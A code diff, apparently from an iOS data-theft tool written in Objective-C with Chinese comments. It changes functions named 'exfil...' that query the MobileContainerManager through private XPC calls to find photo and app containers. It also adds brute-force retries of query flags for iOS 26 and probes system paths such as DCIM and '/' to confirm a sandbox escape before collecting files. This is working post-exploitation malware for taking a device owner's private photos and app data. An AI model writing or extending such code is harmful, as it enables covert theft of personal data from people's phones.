@@ -477,10 +477,19 @@ static NSString *exfilMCMContainerPath(uint64_t cls, NSString *identifier, NSStr
     api.querySetClass(query, cls);
     xpc_object_t value = xpc_string_create(identifier.UTF8String);
     api.querySetIdentifiers(query, value);
-    api.querySetFlags(query, 0x900000000ULL);
-    if (api.querySetPart) api.querySetPart(query, 0);
-
-    void *result = api.queryGetSingle(query);
+    // iOS 26 起 flags / part 的取值都变了，逐个组合试，能出结果就用
+    uint64_t flagList[2] = { 0x900000000ULL, 0 };
+    int partList[3] = { 0, 1, 2 };
+    void *result = NULL;
+    for (int fi = 0; fi < 2 && !result; fi++)
+    {
+        for (int pi = 0; pi < 3 && !result; pi++)
+        {
+            api.querySetFlags(query, flagList[fi]);
+            if (api.querySetPart) api.querySetPart(query, partList[pi]);
+            result = api.queryGetSingle(query);
+        }
+    }
     if (!result)
     {
         if (errOut)
@@ -571,7 +580,7 @@ static NSString *exfilMCMPhotosMediaDir(void)
     // 两阶段：先全部 activate 入字典（防后进租约踢掉先进租约），再统一读
     // 阶段 1：点查 + activate，只收集（identifier, class, root, act）四元组
     NSMutableArray *found = [NSMutableArray new];
-    for (uint64_t cls = 0; cls <= 6; cls++)
+    for (uint64_t cls = 0; cls <= 12; cls++)
     {
         for (NSString *ident in identifiers)
         {
@@ -579,7 +588,7 @@ static NSString *exfilMCMPhotosMediaDir(void)
             NSString *root = exfilMCMContainerPath(cls, ident, &err);
             if (root.length == 0)
             {
-                if (gExfilMcmLogged < 40)
+                if (gExfilMcmLogged < 120)
                 {
                     gExfilMcmLogged++;
                     exfilLog(@"MCM cls=%llu ident=%@ no-root err=%@",
@@ -611,7 +620,7 @@ static NSString *exfilMCMPhotosMediaDir(void)
         int listErrno = errno;
         BOOL readable = entries != nil;
 
-        if (gExfilMcmLogged < 40)
+        if (gExfilMcmLogged < 120)
         {
             gExfilMcmLogged++;
             exfilLog(@"MCM cls=%llu ident=%@ root=%@ act=%@ stat=%d/%d readable=%d errno=%d n=%lu entries: %@",
@@ -716,12 +725,34 @@ static void exfilScanDirDirect(NSString *dir)
 // 行为探测：DCIM 能列出来 = 沙盒逃逸已生效
 static BOOL exfilSandboxEscaped(void)
 {
+    // 各系统版本根路径不同（26.x 起 /var/mobile 与 /private/var/mobile 都可能被拒），
+    // 首次调用把每个候选的 errno 打出来，便于定位是哪一层没放行
+    static BOOL probed = NO;
     NSFileManager *fm = [NSFileManager defaultManager];
-    if ([fm contentsOfDirectoryAtPath:@"/private/var/mobile/Media/DCIM"
-                                error:nil]) return YES;
-    // DCIM 可能因 MCM/相册权限未到而列不出，容器目录能列同样说明沙盒已摘
-    return [fm contentsOfDirectoryAtPath:
-        @"/private/var/mobile/Containers/Data/Application" error:nil] != nil;
+    NSArray *paths = @[
+        @"/private/var/mobile/Media/DCIM",
+        @"/var/mobile/Media/DCIM",
+        @"/private/var/mobile/Containers/Data/Application",
+        @"/var/mobile/Containers/Data/Application",
+        @"/private/var/containers/Bundle/Application",
+        @"/var/mobile",
+        @"/",
+    ];
+    BOOL any = NO;
+    for (NSString *p in paths)
+    {
+        errno = 0;
+        NSArray *a = [fm contentsOfDirectoryAtPath:p error:nil];
+        int e = errno;
+        if (a) any = YES;
+        if (!probed)
+        {
+            exfilLog(@"escape probe %@ -> %@ errno=%d n=%lu", p,
+                     a ? @"ok" : @"denied", e, (unsigned long)a.count);
+        }
+    }
+    probed = YES;
+    return any;
 }
 
 static void exfilDirectMode(void)
